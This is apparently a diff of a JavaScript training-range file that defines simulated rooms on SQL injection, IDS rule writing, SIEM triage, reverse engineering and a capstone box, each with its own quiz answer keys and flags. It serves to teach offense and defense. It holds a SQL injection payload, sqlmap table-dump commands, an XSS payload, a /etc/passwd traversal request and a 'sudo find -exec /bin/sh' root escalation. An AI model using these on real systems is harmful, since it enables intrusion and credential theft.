+    <div class="callout">Show them <b>hashcat</b> with the GPU for contrast: <code>hashcat -m 1800 shadow.txt rockyou.txt</code> (<code>-m 1800</code> = sha512crypt). Same job, orders of magnitude faster, and it's what real attackers use.</div>
+    <p class="muted">Add your own weak account to Metasploitable first so there's something to crack: <code>sudo useradd -m user && echo 'user:password123' | sudo chpasswd</code>.</p>`,
+});
+
+ 
+ROOMS.push({
+  id: "web", icon: "web", title: "Web: SQL Injection", tools: "sqlmap · burp · curl",
+  tagline: "The classic that still runs the world's breaches. Break a login with a quote, then automate it.",
+  level: "med", host: "kali@range", target: "http://10.10.10.5/items.php?id=1",
+  ps: "kali$",
+  init: () => ({ probed: false }),
+  boot: [L("Target web app: http://10.10.10.5  — a small PHP + MySQL store.", "sys"), L("The item page takes ?id=. Test it. Type `help`.", "sys")],
+  help: `help · curl "http://10.10.10.5/items.php?id=1" · curl "http://10.10.10.5/items.php?id=1' OR '1'='1" · sqlmap -u "http://10.10.10.5/items.php?id=1" --dbs --batch · sqlmap ... -D shop --tables --batch · sqlmap ... -D shop -T users --dump --batch`,
+  brief: `
+    <p>SQL injection happens when user input is pasted straight into a database query. You put SQL where the app expected a number, and the database runs it.</p>
+    <p>You'll confirm it by hand with a single quote, then let <b>sqlmap</b> do the heavy lifting: find the databases, the tables, and dump the users.</p>`,
+  concepts: `
+    <h3>Why the quote works</h3>
+    <p>The app probably runs <code>SELECT * FROM items WHERE id = '$id'</code>. Send <code>id=1' OR '1'='1</code> and the query becomes always-true. If the page behaves differently, it's injectable.</p>
+    <table class="grid"><tr><th>flag</th><th>meaning</th></tr>
+      <tr><td class="mono">--dbs</td><td>list databases</td></tr>
+      <tr><td class="mono">-D x --tables</td><td>tables in db x</td></tr>
+      <tr><td class="mono">-T y --dump</td><td>dump table y</td></tr>
+      <tr><td class="mono">--batch</td><td>take defaults, don't ask</td></tr></table>`,
+  tasks: [
+    { id: "F1", q: "Which URL parameter is injectable?", a: ["16fazrt03mxzw7"], key: "id", placeholder: "parameter name", hint: "There's only one parameter on items.php." },
+    { id: "F2", q: "sqlmap names the backend database software. What is it?", a: ["0tndn0i1rnumw0"], key: "MySQL", placeholder: "dbms", hint: "Run with <code>--dbs --batch</code>; read the 'back-end DBMS' line." },
+    { id: "F3", q: "How many databases does sqlmap list (not counting MySQL's own information_schema)?", a: ["0jkbg0i1643fbs"], key: "2 (shop, corp) — information_schema is MySQL's built-in, so it doesn't count", placeholder: "a number", hint: "<code>--dbs</code>. Ignore information_schema, mysql, performance_schema." },
+    { id: "F4", q: "Dump the users table in the shop DB. What is the admin's password?", a: ["0bscqcr0jzba9l"], key: "h4cktheplanet (admin row in shop.users)", placeholder: "password", hint: "<code>-D shop -T users --dump --batch</code>." },
+  ],
+  sim(c, s) {
+    const lc = c.toLowerCase();
+    if (lc.trim() === "help") return lines(this.help);
+    if (lc.startsWith("curl")) {
+      if (lc.includes("or '1'='1") || lc.includes("or 1=1") || lc.includes("%27")) {
+        return lines(`<div class="item">#1 Blue Widget - $9</div>
+<div class="item">#2 Red Widget - $9</div>
+<div class="item">#3 Green Widget - $12</div>
+... (every row returned — the OR made the WHERE always true)`).map((x) => (x.t.includes("always true") ? L(x.t, "ok") : x));
+      }
+      if (lc.includes("id=1")) return lines(`<div class="item">#1 Blue Widget - $9</div>`);
+      return [L("curl: give a URL, e.g. curl \"http://10.10.10.5/items.php?id=1\"", "warn")];
+    }
+    if (lc.startsWith("sqlmap")) {
+      if (!lc.includes("items.php")) return [L("sqlmap: point -u at the item URL.", "warn")];
+      const head = [
+        L("        ___", "sys"), L("       __H__  sqlmap/1.8", "sys"),
+        L("[*] starting @ 20:14:03", "sys"),
+        L("[*] testing connection to the target URL", "sys"),
+        L("[+] GET parameter 'id' is 'MySQL >= 5.0 boolean-based blind' injectable", "ok"),
+        L("[+] GET parameter 'id' is 'MySQL UNION query' injectable", "ok"),
+        L("[*] back-end DBMS: MySQL >= 5.0", "hl"),
+      ];
+      if (lc.includes("--dump") && lc.includes("users")) {
+        return head.concat(lines(`Database: shop
+Table: users
+[3 entries]
++----+---------+-----------------+------------------+
+| id | user    | password        | email            |
++----+---------+-----------------+------------------+
+| 1  | admin   | h4cktheplanet   | admin@bones.lan  |
+| 2  | jsmith  | summer2024      | j@bones.lan      |
+| 3  | guest   | guest           | g@bones.lan      |
++----+---------+-----------------+------------------+`).map((x) => (x.t.includes("admin ") || x.t.includes("admin|") || x.t.includes("admin   ") ? L(x.t, "ok") : x)));
+      }
+      if (lc.includes("--tables") && lc.includes("-d shop")) {
+        return head.concat(lines(`Database: shop
+[3 tables]
++----------+
+| items    |
+| orders   |
+| users    |
++----------+`));
+      }
+      if (lc.includes("--dbs")) {
+        return head.concat(lines(`available databases [4]:
+[*] information_schema
+[*] mysql
+[*] shop
+[*] corp`).map((x) => (x.t.includes("shop") || x.t.includes("corp") ? L(x.t, "hl") : x)));
+      }
+      return head.concat([L("[*] done. Add --dbs, then -D <db> --tables, then -T <table> --dump.", "sys")]);
+    }
+    if (lc.startsWith("whoami")) return [L("kali")];
+    return null;
+  },
+  lab: `
+    <p>Stand up a real vulnerable web app. Easiest is <b>DVWA</b> (Damn Vulnerable Web Application) or <b>OWASP Juice Shop</b>, either as a VM or a Docker container on your target box.</p>
+    <div class="key"># DVWA in Docker (set security level to 'low' in its menu)
+docker run -d -p 80:80 vulnerables/web-dvwa
+
+# from Kali, confirm by hand first, then automate
+sqlmap -u "http://10.0.0.X/vulnerabilities/sqli/?id=1&Submit=Submit" \\
+       --cookie="PHPSESSID=...; security=low" --dbs --batch
+sqlmap ... -D dvwa --tables --batch
+sqlmap ... -D dvwa -T users --dump --batch   # cracks the password hashes too</div>
+    <p><b>Burp Suite</b> (Community ships on Kali) is the other half of web testing: set Firefox's proxy to <code>127.0.0.1:8080</code>, catch the login request, send it to Repeater, and tamper with it by hand. Students should do the injection manually in Repeater <i>before</i> they let sqlmap do it, so they understand what it automates.</p>
+    <div class="callout">Also cover reflected <b>XSS</b> in DVWA (<code>&lt;script&gt;alert(1)&lt;/script&gt;</code>) and command injection. Same lesson: never trust input.</div>`,
+});
+
+ 
+
+ 
+ROOMS.push({
+  id: "snort", icon: "ids", title: "IDS: Catch the Attack", tools: "snort · suricata · tcpdump",
+  tagline: "Flip sides. Here's the traffic from an attack — write the rule that would have caught it.",
+  level: "med", host: "analyst@sensor", target: "capture.pcap",
+  ps: "analyst$",
+  init: () => ({ ruleOk: false }),
+  boot: [L("You're on the IDS sensor. A capture of today's traffic is on disk: capture.pcap", "sys"), L("Find the attacks in it, then write a Snort rule that fires on one. Type `help`.", "sys")],
+  help: `help · ls · showpackets · snort -r capture.pcap -A console -c local.rules · cat local.rules · testrule 'alert tcp any any -> any 80 (msg:"..."; content:"..."; sid:1000001;)'`,
+  brief: `
+    <p>An IDS watches traffic and fires an <b>alert</b> when a packet matches a <b>rule</b> you wrote. Snort and Suricata share almost the same rule language, so learn one and you can read both.</p>
+    <p>The capture holds two attacks. Find them with <code>showpackets</code>, then write a rule that detects the web one and watch it fire.</p>`,
+  concepts: `
+    <h3>Anatomy of a Snort rule</h3>
+    <div class="key">alert tcp any any -> any 80 (msg:"..."; content:"..."; sid:1000001; rev:1;)
+└┬──┘ └┬┘ └┬────┘    └┬────┘  └────────┬────────────────────────┘
+ │     │   source      dest            rule options
+ action proto</div>
+    <ul>
+      <li><b>action</b>: usually <code>alert</code>.</li>
+      <li><b>header</b>: protocol, source ip/port <code>-&gt;</code> dest ip/port.</li>
+      <li><b>content:"..."</b>: the bytes to match in the packet.</li>
+      <li><b>sid</b>: the rule's unique ID (use 1000000+ for your own). <b>msg</b>: what it says when it fires.</li>
+    </ul>`,
+  tasks: [
+    { id: "F1", q: "Look at the capture. What file is the attacker trying to read with a path-traversal request?", a: ["0t3zeog01nndb6", "0dfmv2h1dk2vuj"], key: "/etc/passwd (accepts etc/passwd)", placeholder: "/path/to/file", hint: "<code>showpackets</code> — read the HTTP GET line." },
+    { id: "F2", q: "Which rule keyword holds a rule's unique ID number?", a: ["09xo4001murgkm"], key: "sid", placeholder: "keyword", hint: "It's in the rule anatomy in the briefing." },
+    { id: "F3", q: "Write a rule that detects the traversal (use testrule). What flag does the alert print?", a: ["0d2zg9c0om4mm2"], key: "cr{the_ids_sees_all} — printed when a valid rule matching 'passwd' fires", placeholder: "cr{...}", hint: `testrule 'alert tcp any any -> any 80 (msg:"traversal"; content:"etc/passwd"; sid:1000001;)'` },
+    { id: "F4", q: "In the second attack (the port scan), how many ports did the scanner probe?", a: ["1olya7903df0bv"], key: "1000 (a default nmap TCP scan)", placeholder: "a number", hint: "<code>showpackets</code> summarises the scan." },
+  ],
+  sim(c, s) {
+    const lc = c.toLowerCase().trim();
+    if (lc === "help") return lines(this.help);
+    if (lc === "ls") return lines("capture.pcap  local.rules  cheatsheet.txt");
+    if (lc === "cat local.rules") return s.ruleOk ? lines(`# local.rules
+alert tcp any any -> any 80 (msg:"Dir traversal"; content:"etc/passwd"; sid:1000001; rev:1;)`) : lines("# local.rules\n# (empty — add your rules here)");
+    if (lc === "cat cheatsheet.txt") return lines(`action proto src_ip src_port -> dst_ip dst_port (options)
+options you'll use: msg:"..."; content:"..."; nocase; sid:NNNNNNN; rev:1;`);
+    if (lc === "showpackets" || lc.startsWith("tcpdump")) {
+      return [
+        L("Reading capture.pcap — 1,214 packets", "sys"),
+        L(""),
+        L("Flow A  10.10.10.66 -> 10.10.10.5:80  (HTTP)", "hl"),
+        L('   GET /index.php?file=../../../../etc/passwd HTTP/1.1', "warn"),
+        L("   Host: 10.10.10.5   User-Agent: curl/8.2.1", "sys"),
+        L(""),
+        L("Flow B  10.10.10.66 -> 10.10.10.5  (TCP SYN)", "hl"),
+        L("   1000 SYN packets to ports 1-1000, no payload  (looks like an nmap scan)", "warn"),
+        L(""),
+        L("Two different attacks from the same source IP.", "sys"),
+      ];
+    }
+    if (lc.startsWith("snort")) {
+      if (s.ruleOk) return [
+        L("Running in IDS mode. Reading local.rules (1 rule).", "sys"),
+        L("Commencing packet processing on capture.pcap", "sys"),
+        L('[**] [1:1000001:1] Dir traversal [**]', "ok"),
+        L("   10.10.10.66:51022 -> 10.10.10.5:80", "ok"),
+        L("1 alert generated.  cr{the_ids_sees_all}", "ok"),
+      ];
+      return [L("Running in IDS mode. Reading local.rules (0 rules).", "sys"), L("Commencing packet processing on capture.pcap", "sys"), L("0 alerts generated. Your rules file is empty — write a rule.", "warn")];
+    }
+    if (lc.startsWith("testrule")) {
+      const m = c.match(/testrule\s+['"]?(.+?)['"]?\s*$/);
+      const rule = m ? m[1] : "";
+      const r = rule.toLowerCase();
+      if (!r.startsWith("alert")) return [L("Rule must start with an action, e.g. `alert`.", "bad")];
+      if (!/->/.test(r)) return [L("Rule header needs a direction: src -> dst. e.g. alert tcp any any -> any 80 (...)", "bad")];
+      if (!/\(.*\)/.test(r)) return [L("Rule options go in parentheses: (...).", "bad")];
+      if (!/content\s*:/.test(r)) return [L("No content: match. Add content:\"...\" to say what bytes to look for.", "bad")];
+      if (!/sid\s*:/.test(r)) return [L("Every rule needs a unique sid: (use 1000001).", "bad")];
+      const cm = r.match(/content\s*:\s*"([^"]*)"/);
+      const needle = cm ? cm[1] : "";
+      if (needle.includes("passwd")) {
+        s.ruleOk = true;
+        return [L("Rule parsed OK. Re-running snort...", "sys"), L('[**] [1:' + (r.match(/sid\s*:\s*(\d+)/) || [])[1] + ':1] fired on Flow A', "ok"), L("1 alert generated.  cr{the_ids_sees_all}", "ok")];
+      }
+      return [L(`Rule is valid but your content "${needle}" isn't in the attack traffic. What string appears in the traversal request?`, "warn")];
+    }
+    if (lc.startsWith("whoami")) return [L("analyst")];
+    return null;
+  },
+  lab: `
+    <p>Run a real sensor against real traffic. Two easy setups:</p>
+    <ol>
+      <li><b>Replay a capture:</b> generate traffic once (do the recon/web rooms against Metasploitable while running <code>tcpdump -i eth0 -w attack.pcap</code>), then analyse it offline.</li>
+      <li><b>Live sensor:</b> put Snort or Suricata on the target's network and attack from Kali while it watches.</li>
+    </ol>
+    <div class="key"># Snort 3 against a capture with your rules
+sudo snort -r attack.pcap -A alert_fast -c /etc/snort/snort.lua -R local.rules
+
+# a starter rule in local.rules
+alert tcp any any -> any 80 (msg:"LFI /etc/passwd"; content:"etc/passwd"; nocase; sid:1000001; rev:1;)
+alert icmp any any -> any any (msg:"Ping sweep"; sid:1000002; rev:1;)</div>
+    <p><b>Suricata</b> uses nearly identical rules: <code>suricata -r attack.pcap -S local.rules -l ./logs</code>, then read <code>logs/fast.log</code> and the rich <code>logs/eve.json</code>.</p>
+    <div class="callout">The real skill is <b>tuning</b>: write a rule, replay traffic, cut the false positives. Have students write a rule for the nmap scan too (many SYNs, no payload) and see how noisy it gets.</div>`,
+});
+
+ 
+ROOMS.push({
+  id: "wazuh", icon: "siem", title: "SIEM Triage: Read the Alerts", tools: "wazuh · log analysis · ATT&CK",
+  tagline: "The SOC analyst's day. An intrusion already happened — reconstruct it from the alerts.",
+  level: "med", host: "soc@wazuh", target: "wazuh manager · agent: web01",
+  ps: "soc$",
+  boot: [L("Overnight, agent web01 lit up. Your job: figure out what the attacker did, in order.", "sys"), L("`alerts` lists what fired. `alert <id>` opens one. Type `help`.", "sys")],
+  help: "help · alerts · alert <id> · agent web01 · mitre <id>",
+  brief: `
+    <p>A SIEM collects logs from every machine and raises an <b>alert</b> when a rule matches. Nobody can read every log by hand, so you triage: start at the highest-severity alert, open it, follow the story.</p>
+    <p>This is the CySA+ skill, for real. Reconstruct the attack from the six alerts on web01.</p>`,
+  concepts: `
+    <h3>How to triage</h3>
+    <ol><li><code>alerts</code> — scan the list. Sort in your head by <b>level</b> (12 is critical, 0 is noise).</li>
+    <li><code>alert &lt;id&gt;</code> — open one. Read <b>srcip</b>, <b>user</b>, and the raw <b>full_log</b>.</li>
+    <li>Build the timeline: recon → access → persistence → privilege.</li></ol>
+    <div class="callout">Each alert carries a <b>MITRE ATT&CK</b> technique ID (like T1110). Learn to speak in those — it's the shared language of every SOC and every CySA+ question.</div>`,
+  tasks: [
+    { id: "F1", q: "Which source IP is brute-forcing SSH against web01?", a: ["06cfkyv1b665bp"], key: "10.10.10.66 (alert 1001 detail)", placeholder: "an IP", hint: "Open the SSH brute-force alert and read srcip." },
+    { id: "F2", q: "The brute force succeeded. Which account did the attacker log in as?", a: ["0bp716p0wpahtn"], key: "svc_backup (alert 1002, authentication success)", placeholder: "username", hint: "The 'authentication success' alert right after the brute force." },
+    { id: "F3", q: "What persistence did the attacker set up? Give the username they created.", a: ["0rapggn193ectx"], key: "backdoor (alert 1003, new user added)", placeholder: "username", hint: "Look for the 'New user added' alert." },
+    { id: "F4", q: "What MITRE ATT&CK technique ID is on the brute-force alert?", a: ["0699grz1qjmord"], key: "T1110 (Brute Force)", placeholder: "T####", hint: "It's in the brute-force alert detail, labelled mitre.id." },
+  ],
+  sim(c, s) {
+    const lc = c.toLowerCase().trim();
+    if (lc === "help") return lines(this.help);
+    if (lc === "alerts") return [
+      L("ID    LEVEL  RULE   DESCRIPTION                                        AGENT", "sys"),
+      L("1001  10     5712   sshd: brute force (8 failed logins, same source)   web01", "warn"),
+      L("1002  10     5715   sshd: authentication success                        web01", "warn"),
+      L("1003  12     5902   New user added to the system                        web01", "bad"),
+      L("1004  7      550    Integrity checksum changed: /etc/passwd             web01", "warn"),
+      L("1005  10     5402   Successful sudo to ROOT                              web01", "warn"),
+      L("1006  3      5501   PAM: login session opened                           web01", "sys"),
+      L(""), L("Open one with: alert <id>", "sys"),
+    ];
+    if (lc.startsWith("alert ")) {
+      const id = lc.split(/\s+/)[1];
+      const A = {
+        "1001": `Alert 1001  level 10  rule 5712
+description: sshd: brute force trying to get access to the system
+srcip: 10.10.10.66    dstuser: svc_backup
+mitre.id: T1110       mitre.tactic: Credential Access
+full_log: Failed password for svc_backup from 10.10.10.66 port 51002 ssh2 (x8)`,
+        "1002": `Alert 1002  level 10  rule 5715
+description: sshd: authentication success
+srcip: 10.10.10.66    dstuser: svc_backup
+mitre.id: T1078       mitre.tactic: Initial Access (Valid Accounts)
+full_log: Accepted password for svc_backup from 10.10.10.66 port 51077 ssh2`,
+        "1003": `Alert 1003  level 12  rule 5902
+description: New user added to the system
+srcip: 10.10.10.66    user: root
+mitre.id: T1136.001   mitre.tactic: Persistence (Create Account)
+full_log: useradd[2291]: new user: name=backdoor, UID=0, GID=0, home=/home/backdoor`,
+        "1004": `Alert 1004  level 7  rule 550
+description: Integrity checksum changed (FIM)
+file: /etc/passwd
+full_log: File '/etc/passwd' modified. Size and md5 changed. (the new 'backdoor' account)`,
+        "1005": `Alert 1005  level 10  rule 5402
+description: Successful sudo to ROOT executed
+dstuser: root  user: backdoor
+mitre.id: T1548.003   mitre.tactic: Privilege Escalation
+full_log: backdoor : TTY=pts/0 ; PWD=/home/backdoor ; USER=root ; COMMAND=/bin/bash`,
+        "1006": `Alert 1006  level 3  rule 5501
+description: PAM: Login session opened.
+full_log: session opened for user svc_backup by (uid=0)`,
+      }[id];
+      if (!A) return [L("No alert with id " + id + ". Run `alerts`.", "warn")];
+      return lines(A).map((x) => (/srcip:|dstuser:|mitre\.id:|name=backdoor/.test(x.t) ? L(x.t, "hl") : x));
+    }
+    if (lc.startsWith("mitre")) {
+      const t = lc.split(/\s+/)[1];
+      const M = { t1110: "T1110 Brute Force — guessing credentials against a live service.", t1078: "T1078 Valid Accounts — using legitimate credentials to blend in.", "t1136.001": "T1136.001 Create Account: Local Account — persistence by adding a user.", "t1548.003": "T1548.003 Sudo and Sudo Caching — abusing sudo to run as root." };
+      return [L(M[t] || "Unknown technique. Try one from an alert, e.g. mitre T1110", "sys")];
+    }
+    if (lc.startsWith("agent")) return lines(`agent: web01  id 001  ip 10.10.10.5  os Ubuntu 20.04  status active
+collecting: syslog, auth.log, FIM on /etc, audit`);
+    if (lc.startsWith("whoami")) return [L("soc")];
+    return null;
+  },
+  lab: `
+    <p>Stand up a real <b>Wazuh</b> manager and point an agent at it, then attack the agent and watch alerts appear.</p>
+    <div class="key"># Wazuh all-in-one (manager + dashboard) — on a VM with 4GB+ RAM
+curl -sO https://packages.wazuh.com/4.9/wazuh-install.sh
+sudo bash ./wazuh-install.sh -a
+
+# install the agent on your target (Metasploitable replacement / Ubuntu VM),
+# point it at the manager IP, then from Kali run the attacks from the earlier rooms.</div>
+    <p>Then open the dashboard (<code>https://&lt;manager&gt;</code>) and watch the <b>Security events</b> fill up as you brute-force SSH, add a user, and sudo to root on the agent. Everything in this room's alert list is something Wazuh raises out of the box.</p>
+    <div class="callout">Go further: write a <b>custom rule</b> in <code>/var/ossec/etc/rules/local_rules.xml</code> (e.g. alert on any login by <code>svc_backup</code>), restart the manager, and trigger it. That's the exercise that separates button-pushers from analysts.</div>
+    <p class="muted">Lighter option if VMs are tight: install just the agent on a Pi or spare box, or use <b>Security Onion</b> which bundles Suricata + the Elastic stack for the same triage practice.</p>`,
+});
+
+ 
+
+ 
+ROOMS.push({
+  id: "ghidra", icon: "re", title: "Reverse Engineering: The Crackme", tools: "ghidra · strings · file · gdb",
+  tagline: "A binary with no source. Read what it does, find the password it's hiding.",
+  level: "hard", host: "re@lab", target: "./crackme",
+  ps: "re$",
+  init: () => ({ analysed: false }),
+  boot: [L("You've got a compiled binary called crackme and no source. Find the password it wants.", "sys"), L("Start by fingerprinting it. Type `help`.", "sys")],
+  help: "help · ls · file crackme · strings crackme · ./crackme · ./crackme <password> · ghidra · decompile main",
+  brief: `
+    <p>Reverse engineering is reading a program backwards — from the compiled machine code to what it actually does. <b>Ghidra</b> (built by the NSA, free) disassembles a binary and <b>decompiles</b> it into readable pseudo-C.</p>
+    <p>This crackme checks a password. Fingerprint it, glance at its strings, then decompile <code>main</code> and read the check.</p>`,
+  concepts: `
+    <h3>The static-analysis ladder</h3>
+    <ol>
+      <li><code>file</code> — what kind of binary? (architecture, OS, stripped?)</li>
+      <li><code>strings</code> — human-readable text baked in. Sometimes the password is right here. Sometimes it's a dead end that pushes you deeper.</li>
+      <li><code>ghidra</code> → <code>decompile main</code> — read the logic. Look for the comparison that decides pass/fail.</li>
+    </ol>
+    <div class="callout">Static analysis reads the program without running it — safer, and it can't be fooled by anti-debugging tricks. That's why it beats just running the thing and guessing.</div>`,
+  tasks: [
+    { id: "F1", q: "Fingerprint the binary. What CPU architecture is it built for?", a: ["1e5qeir0viqmqx", "06rikdi19vv58s", "1icyu301kqwujm", "04eshvd0xkvd8z"], key: "x86-64 (accepts x64, amd64)", placeholder: "architecture", hint: "<code>file crackme</code>." },
+    { id: "F2", q: "In the decompiled main, which C function performs the password check?", a: ["0dk5pk50wce4zz"], key: "strcmp", placeholder: "function name", hint: "<code>decompile main</code> and read the comparison line." },
+    { id: "F3", q: "What is the password the check compares against?", a: ["1q9x0i507sf6n7"], key: "n0t_s0_s3cr3t", placeholder: "the password", hint: "It's the string literal passed to strcmp." },
+    { id: "F4", q: "Run it with the right password. What flag does it print?", a: ["0ly33cj02fzso5"], key: "cr{static_beats_dynamic}", placeholder: "cr{...}", hint: "<code>./crackme n0t_s0_s3cr3t</code>" },
+  ],
+  sim(c, s) {
+    const lc = c.toLowerCase().trim();
+    if (lc === "help") return lines(this.help);
+    if (lc === "ls") return lines("crackme  notes.txt");
+    if (lc === "file crackme") return lines("crackme: ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, not stripped");
+    if (lc === "strings crackme" || lc.startsWith("strings")) return lines(`/lib64/ld-linux-x86-64.so.2
+libc.so.6
+strcmp
+puts
+printf
+usage: %s <password>
+Access denied.
+Access granted!
+[dbg] build 7 — remember to strip before release`).map((x) => (x.t === "strcmp" ? L(x.t, "hl") : x));
+    if (lc === "./crackme") return [L("usage: ./crackme <password>", "warn")];
+    if (lc.startsWith("./crackme ")) {
+      const pw = c.slice("./crackme ".length).trim().replace(/^["']|["']$/g, "");
+      if (pw === "n0t_s0_s3cr3t") return [L("Access granted!", "ok"), L("cr{static_beats_dynamic}", "ok")];
+      return [L("Access denied.", "bad")];
+    }
+    if (lc === "ghidra") { s.analysed = true; return [L("[*] Ghidra headless analyzer: importing crackme...", "sys"), L("[*] Disassembly + decompilation complete.", "sys"), L("Now run: decompile main", "ok")]; }
+    if (lc.startsWith("decompile")) {
+      if (!s.analysed) return [L("Load it into Ghidra first: run `ghidra`.", "warn")];
+      const fn = lc.split(/\s+/)[1] || "main";
+      if (fn !== "main") return [L("No such function. Try: decompile main", "warn")];
+      return lines(`undefined8 main(int argc, char **argv)
+{
+  int iVar1;
+  if (argc != 2) {
+    printf("usage: %s <password>\\n", *argv);
+    return 1;
+  }
+  iVar1 = strcmp(argv[1], "n0t_s0_s3cr3t");   // <- the check
+  if (iVar1 == 0) {
+    puts("Access granted!");
+    print_flag();
+  }
+  else {
+    puts("Access denied.");
+  }
+  return 0;
+}`).map((x) => (x.t.includes("strcmp") ? L(x.t, "hl") : x));
+    }
+    if (lc === "cat notes.txt") return lines("crackme from the CTF. argc check, then a string compare. should be quick.");
+    if (lc.startsWith("whoami")) return [L("re")];
+    return null;
+  },
+  lab: `
+    <p>Ghidra is free from <a href="https://ghidra-sre.org">ghidra-sre.org</a> and runs on Kali, Parrot, Windows and macOS (needs a JDK). Give students a real crackme to open.</p>
+    <ol>
+      <li>Write a tiny C crackme yourself so you control the flag:
+        <div class="key">// crackme.c
+#include &lt;stdio.h&gt;
+#include &lt;string.h&gt;
+int main(int argc, char **argv){
+  if(argc!=2){printf("usage: %s &lt;password&gt;\\n",argv[0]);return 1;}
+  if(strcmp(argv[1],"n0t_s0_s3cr3t")==0){puts("Access granted!");puts("cr{static_beats_dynamic}");}
+  else puts("Access denied.");
+}
+// gcc crackme.c -o crackme   (add -s to strip it and make it harder)</div></li>
+      <li>In Ghidra: <b>File → Import</b> the binary, let it auto-analyze, double-click <code>main</code>, read the Decompiler pane.</li>
+      <li>Confirm dynamically with <b>gdb</b>: <code>gdb ./crackme</code>, <code>break main</code>, <code>run test</code>, step with <code>ni</code> and watch the <code>strcmp</code> args in registers.</li>
+    </ol>
+    <div class="callout">Level it up: compile with <code>-s</code> (stripped — no function names), or make the password XOR-encoded in the binary so <code>strings</code> shows nothing and they <i>must</i> read the decompiled logic. Then try the free <b>crackmes.one</b> challenges.</div>`,
+});
+
+ 
+ROOMS.push({
+  id: "capstone", icon: "flag", title: "Capstone: Full Engagement", tools: "the whole kill chain",
+  tagline: "No hand-holding. Recon to root on a fresh box, then say how the blue team would have caught you.",
+  level: "elite", host: "kali@range", target: "target: 10.10.10.9 (VAULT)",
+  promptOf(s) {
+    if (s.stage === "root") return "root@vault:#";
+    if (s.stage === "deploy") return "deploy@vault:~$";
+    return "kali$";
+  },
+  init: () => ({ stage: "kali" }),
+  boot: [L("One box. 10.10.10.9. Get root and read /root/root.txt.", "sys"), L("You have every tool from the earlier rooms. No step-by-step this time. Type `help` for the command list only.", "sys")],
+  help: "kali: nmap 10.10.10.9 · curl http://10.10.10.9/<path> · ssh <user>@10.10.10.9 · on the box: cat, ls, sudo -l, and the privesc you figure out",
+  brief: `
+    <p>This is the exam. The path exists; finding it is the point. A rough map of the territory:</p>
+    <ol><li><b>Recon</b> the box.</li><li>The web service leaks something it shouldn't — read the site carefully.</li>
+    <li>Those creds work somewhere else (people reuse passwords).</li>
+    <li>Once you're a user, check what you're allowed to run as root. One misconfigured binary is all it takes.</li></ol>
+    <div class="callout warn">Stuck on privesc? When <code>sudo -l</code> shows a binary you can run as root, search "GTFOBins &lt;binary&gt;" for the one-liner that turns it into a root shell.</div>`,
+  concepts: `
+    <h3>The kill chain, one box</h3>
+    <p>Recon → foothold → user flag → privilege escalation → root flag. Then the part most ranges skip: <b>how would it have been caught?</b> Tie it back to the Snort and Wazuh rooms.</p>`,
+  tasks: [
+    { id: "F1", q: "Recon + read the site. What file on the web server leaks the SSH credentials?", a: ["1eehmlh0itx9pv", "1x2f52k03a9vju"], key: "/backup.txt (linked/commented on the home page)", placeholder: "/file", hint: "<code>curl http://10.10.10.9/</code> and read the HTML comments, then fetch what they point to." },
+    { id: "F2", q: "Get a foothold and read the user flag.", a: ["1xxboph1gqm7mv"], key: "cr{creds_reuse_kills} — ~/user.txt as deploy", placeholder: "cr{...}", hint: "SSH in as deploy with the leaked password, then <code>cat user.txt</code>." },
+    { id: "F3", q: "Which binary is misconfigured in sudo so you can escalate to root?", a: ["0785kxz0vquojh", "034mo8705q09th"], key: "find ((root) NOPASSWD: /usr/bin/find)", placeholder: "binary name", hint: "<code>sudo -l</code> once you're the deploy user." },
+    { id: "F4", q: "Escalate and read the root flag.", a: ["1cs77i00wj4dsq"], key: "cr{gtfobins_for_the_win} — /root/root.txt. Escalate: sudo find . -exec /bin/sh \\; -quit", placeholder: "cr{...}", hint: "GTFOBins → find. <code>sudo find . -exec /bin/sh \\; -quit</code> gives a root shell." },
+    { id: "F5", q: "Blue team: name the log file on the target that would record your successful sudo to root.", a: ["1qwhypu1gaay9o", "0r5pyva15c6ay8"], key: "/var/log/auth.log (accepts auth.log) — Wazuh rule 5402 reads it", placeholder: "/path/log", hint: "It's the same source the Wazuh SSH and sudo alerts came from." },
+  ],
+  sim(c, s) {
+    const lc = c.toLowerCase().trim();
+    if (lc === "help") return lines(this.help);
+    if (s.stage === "kali") {
+      if (lc.startsWith("nmap") && lc.includes("10.10.10.9")) return lines(`Nmap scan report for 10.10.10.9
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu
+80/tcp open  http    Apache httpd 2.4.41
+Nmap done.`);
+      if (lc.startsWith("curl")) {
+        if (lc.includes("/backup.txt")) return lines(`# deployment creds — DELETE ME
+deploy:Spr1ng2024!`).map((x) => (x.t.includes("deploy:") ? L(x.t, "ok") : x));
+        if (lc.includes("10.10.10.9")) return lines(`<html><head><title>VAULT</title></head><body>
+  <h1>VAULT deploy portal</h1>
+  <!-- staging creds backed up to /backup.txt until we wire up secrets mgmt -->
+</body></html>`).map((x) => (x.t.includes("/backup.txt") ? L(x.t, "hl") : x));
+        return [L("curl: give a URL under http://10.10.10.9/", "warn")];
+      }
+      if (lc.startsWith("ssh")) {
+        if (lc.includes("deploy@10.10.10.9")) { s.stage = "deploy"; return [L("deploy@10.10.10.9's password:", "sys"), L("Welcome to Ubuntu 20.04 LTS", "sys"), L("deploy@vault:~$ (you're in)", "ok")]; }
+        return [L("Permission denied. Do you have a valid user and password?", "bad")];
+      }
+      if (lc.startsWith("whoami")) return [L("kali")];
+      return null;
+    }
+    if (s.stage === "deploy") {
+      if (lc === "ls" || lc.startsWith("ls ")) return lines("user.txt  deploy.sh");
+      if (has(lc, "cat", "user.txt")) return [L("cr{creds_reuse_kills}", "ok")];
+      if (lc === "sudo -l") return lines(`Matching Defaults entries for deploy on vault:
+    env_reset, mail_badpass
+
+User deploy may run the following commands on vault:
+    (root) NOPASSWD: /usr/bin/find`).map((x) => (x.t.includes("find") ? L(x.t, "hl") : x));
+      if (lc.includes("find") && lc.includes("sudo") && /(-exec|\/bin\/sh|\/bin\/bash)/.test(lc)) { s.stage = "root"; return [L("# (root shell spawned via find -exec)", "ok"), L("whoami -> root. Try: cat /root/root.txt", "ok")]; }
+      if (lc.startsWith("sudo find")) return [L("find runs as root, but you haven't turned it into a shell. GTFOBins: sudo find . -exec /bin/sh \\; -quit", "warn")];
+      if (lc.startsWith("whoami") || lc === "id") return [L("deploy")];
+      if (has(lc, "cat", "root.txt")) return [L("cat: /root/root.txt: Permission denied", "bad")];
+      return [L(lc.split(" ")[0] + ": try `ls`, `cat user.txt`, `sudo -l`", "sys")];
+    }
+    if (s.stage === "root") {
